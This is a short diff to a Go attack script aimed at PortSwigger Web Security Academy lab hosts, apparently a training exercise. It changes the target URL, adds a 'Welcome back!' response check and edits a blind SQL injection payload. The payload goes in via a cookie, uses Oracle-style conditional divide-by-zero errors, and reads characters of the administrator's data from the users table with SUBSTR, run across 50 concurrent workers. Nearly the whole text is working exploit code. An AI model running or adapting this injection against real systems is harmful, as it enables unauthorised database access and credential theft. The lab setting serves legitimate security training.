@@ -8,7 +8,8 @@ import (
 )
 
 const (
-	TargetURL           = "https://0a95006d03f36e7a80061cea00e6005f.web-security-academy.net/filter?category=Pets"
+	TargetURL           = "https://0ab50099040ff2dad4d57a4a0023003a.web-security-academy.net/"
+	ConditionalResponse = "Welcome back!"
 	MaxWorkers          = 50
 	passLen             = 20
 	chars               = "abcdefghijklmnopqrstuvwxyz" + // a-z
@@ -107,7 +108,7 @@ func attack(ctx context.Context, pos int, ch rune) bool {
 	if err != nil {
 		return false
 	}
-	condition := fmt.Sprintf("SUBSTR((SELECT password from users where username=%%27administrator%%27),%d,1)=%%27%c%%27", pos, ch)
+	condition := fmt.Sprintf("SUBSTR((SELECT username from users where username=%%27administrator%%27),%d,1)=%%27%c%%27", pos, ch)
 	
 	exploitedCookie := fmt.Sprintf("%%27 or (select case when(%s) then 1/0 else 1 end from dual where rownum=1)=1 -- ", condition)
 
